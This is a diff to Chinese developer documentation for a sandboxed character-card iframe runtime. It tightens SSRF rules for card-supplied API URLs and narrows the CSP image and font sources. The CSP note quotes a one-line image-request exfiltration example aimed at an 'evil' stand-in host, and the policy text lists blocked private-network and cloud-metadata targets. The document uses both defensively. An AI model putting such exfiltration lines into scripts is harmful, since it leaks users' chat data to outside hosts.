@@ -311,8 +311,8 @@ JSR 卡可以带自己的 OpenAI 兼容 API 源（URL + Key + 模型），并在
 | `generate(config)` | ✅ | `POST <apiurl>/chat/completions`，默认返回最终文本；`should_stream:true` 时宿主转发 SSE/JSON 增量（`iframe_events.STREAM_TOKEN_RECEIVED_INCREMENTALLY` / `..._FULLY`），最终 `Promise` 仍解析为完整文本。支持 `custom_api` / `user_input` / `injects` / `overrides.chat_history.prompts`；`should_scan:true` 的 scan-only inject（`position:"none"`）会先按当前聊天世界书（会话副本优先）扫描并注入命中条目 |
 | `generateRaw(config)` | ⚠️ | `generate` 的别名；没有 JSR 的 raw 注入细节 |
 | `stopGenerationById(id)` / `stopAllGeneration()` | ✅ | 通过 `generate.stop` / `generate.stop-all` 中止宿主侧请求，返回 `Promise<boolean>`；`/stop` 也会同时中止 ST 主生成 |
-| `getModelList` 的 URL 规则 | — | 必须是无 query/hash 的 base URL；`https://`，或仅 loopback（`localhost` / `127.0.0.1` / `::1`）允许 `http://`；URL 内不能带账号密码 |
-| 目标地址策略 | — | 非 loopback 必须是 `https://`。拒绝 RFC1918、link-local、unique-local、CGNAT、`0.0.0.0`、组播/保留/文档地址及其 IPv4-mapped / NAT64 形式，也拒绝云元数据主机名、单标签主机名和 `.local` / `.internal` / `.home.arpa` 等私有用途域名。拒绝是结构化的 `TAVERN_FRONTEND_TARGET_BLOCKED`（含 `reason` 与 `host`），不会改连其它端点 |
+| `getModelList` 的 URL 规则 | — | 必须是无 query/hash 的 base URL；`https://`，或 `http://` 仅限部署显式声明的 loopback 代理（见「目标地址策略」）；URL 内不能带账号密码 |
+| 目标地址策略 | — | **loopback 默认拒绝**：只有部署方设置 `DSH_SOULMOJITO_FRONTEND_LOOPBACK_ORIGIN`（精确 origin，如 `http://127.0.0.1:8181`）后，该 origin 才可达；卡自己无法开启，也到不了其它本地端口。其它目标必须是 `https://`。拒绝 RFC1918、link-local、unique-local、CGNAT、`0.0.0.0`、组播/保留/文档地址及其 IPv4-mapped / NAT64 形式，也拒绝云元数据主机名、单标签主机名和 `.local` / `.internal` / `.home.arpa` 等私有用途域名。拒绝是结构化的 `TAVERN_FRONTEND_TARGET_BLOCKED`（含 `reason` 与 `host`），不会改连其它端点 |
 | 请求上限 | — | 180s 超时、8MB 响应、2M 字符提示词、256 条消息；错误信息会 redact API Key |
 
 生成成功后 shim 还会在 iframe 内派发 `iframe_events.GENERATION_ENDED`
@@ -329,11 +329,13 @@ JSR 卡可以带自己的 OpenAI 兼容 API 源（URL + Key + 模型），并在
 > 在这一次 RPC 中把它转发给宿主，宿主用完即弃；不会进入 snapshot、state.json、
 > 管理面板或错误消息。
 
-> **没有新增 `frontendAllowPrivateNetwork` 开关**：卡的 API 源来自不可信前端，
-> 若把开关落进 `state.json`，就要新增持久字段、面板控件与客户端 bundle，等于给
-> 「SSRF 代理」留一个长期可开启的入口。本地或局域网推理服务应通过只监听 loopback
-> 的隧道/反向代理暴露，继续走既有 loopback 例外。若将来确有需求，开关必须默认
-> 关闭、在设置页展示风险，并在每次请求时重新读取（不能缓存授权结果）。
+> **loopback 例外改为部署级显式声明**：卡的 API 源来自不可信前端，所以 loopback
+> 默认整体拒绝——卡自带 URL 也带 key，若能指向任意本地端口，就等于把宿主变成一个
+> 可读回响应的本地探测器。部署方需要本地推理服务（只监听 loopback 的隧道/反向代理）
+> 时，在启动插件的环境里设置 `DSH_SOULMOJITO_FRONTEND_LOOPBACK_ORIGIN=<精确 origin>`
+> （如 `http://127.0.0.1:8181`）；只有该 origin 可达，卡无法自行开启，也到不了
+> 其它本地端口。开关不落 `state.json`、不在面板暴露，每次请求重新读取，不给
+> 「SSRF 代理」留长期可开启的持久入口。
 
 ### 2.5 沙箱存储：localStorage 与虚拟 IndexedDB（2026-10-22）
 
@@ -451,8 +453,13 @@ iframe 头里会注入（走 CSP 白名单的 jsdelivr）：
 > Vue 3.5.40 / vue-router 4.6.4 / Zod 4.4.3 固定版本；Vue 与 Vue Router 用
 > `cdn.jsdelivr.net`，Zod 通过 `+esm` 模块设置 `window.z`。三者都在 CSP 的
 > `script-src` 白名单内，不需要打开「允许外部资源」。
-> CSP `font-src` 同时放行 `data:`、`blob:` 与 `https:`——卡把字体解密到 blob URL
-> 后再 `@font-face` 是常见做法。
+> CSP `img-src` / `font-src` 放行 `data:`、`blob:` 与**同一个 CDN 白名单**——
+> 卡把字体解密到 blob URL 后再 `@font-face`、把图片以 data/blob 内联都是常见做法。
+> 白名单外的图床/字体 CDN 会被拦截：`img-src` 的裸 `https:` 曾被卡脚本当作外发通道
+> （`new Image().src = 'https://evil/?' + 数据`），因此改为显式域名白名单。
+> 需要跨域图床时开启「允许美化前端加载外部资源」。
+> `media-src` 仍放行 `https:`：音频播放（`playAudio` 的 CDN 音源）依赖它，这是已知的
+> 残留外发通道。
 
 > 白名单外的 CDN / HTTPS API：在设置页开启「允许美化前端加载外部资源」后，
 > `script-src` / `style-src` / `connect-src` 会额外放行 `https:`（`connect-src` 同时保留 `blob:`，卡生成的 blob URL 可被 `fetch` 读取）。开启后外部脚本
@@ -495,7 +502,7 @@ iframe 头里会注入（走 CSP 白名单的 jsdelivr）：
 | `getModelList({apiurl, key})` | ✅ | 见 §2.4：返回模型 id 数组；Key 不回传 |
 | `stopGenerationById` / `stopAllGeneration` | ⚠️ | 返回 `false`（非流式无可取消句柄） |
 | `getCharData(name?)` | ✅ | JSR 形状 `v1CharData`（顶层 + `.data`），带真实头像 URL；非当前角色返回 `null`（同步面只装载当前卡） |
-| `getCharacter(name)` | ✅ | 异步读角色卡原始数据（`character.get`），未知名字返回 `null` |
+| `getCharacter(name)` | ⚠️ | 异步读角色卡原始数据（`character.get`）。身份由 helper 绑定决定，**只能读当前会话的角色**：别的名字返回 403（不泄露他人卡内容），未知名字返回 `null` |
 | `getCharacterNames()` / `getCharacterIds()` / `getCurrentCharacterName()` / `getCurrentCharacterId()` | ✅ | 快照同步面 |
 | `getCharAvatarPath(name?)` | ⚠️ | 只对当前角色返回头像 URL，其它名字 `null` |
 | `getChatHistoryBrief()` / `getChatHistoryDetail()` | ✅ | 从快照消息派生（`mes`/`is_user`/`extra`） |
@@ -743,9 +750,11 @@ await triggerSlash('/openpanel'); // 本地执行，不产生 helper 请求
 - `TavernHelper.generate` 的 `custom_api.key` 只随单次 RPC 进入宿主 Node 进程，
   用于 outbound `Authorization`；不写 snapshot/state.json/日志，错误消息会 redact。
   只对信任的卡配置 API 源。
-- `TavernHelper.generate` 只允许公网 `https://` 主机或显式 loopback；私有网段、
-  link-local、unique-local、云元数据地址会被结构化拒绝（`TAVERN_FRONTEND_TARGET_BLOCKED`），
-  不会改连其它端点。策略只检查 URL 字面，不做 DNS 解析，因此公网域名重绑定到内网
-  仍是残余风险；不要把 loopback 代理或内网服务暴露到公网。
+- `TavernHelper.generate` 默认只允许公网 `https://` 主机；loopback 需部署方设置
+  `DSH_SOULMOJITO_FRONTEND_LOOPBACK_ORIGIN` 显式声明一个精确 origin，卡无法自行开启，
+  也到不了其它本地端口。私有网段、link-local、unique-local、云元数据地址会被结构化
+  拒绝（`TAVERN_FRONTEND_TARGET_BLOCKED`），不会改连其它端点。策略只检查 URL 字面，
+  不做 DNS 解析，因此公网域名重绑定到内网仍是残余风险；不要把 loopback 代理或内网
+  服务暴露到公网。
 - `replaceVariables` 是**整表替换**：忘了展开旧值就等于把所有变量清空。
   不确定时用 `insertOrAssignVariables` 或 `updateVariablesWith`。
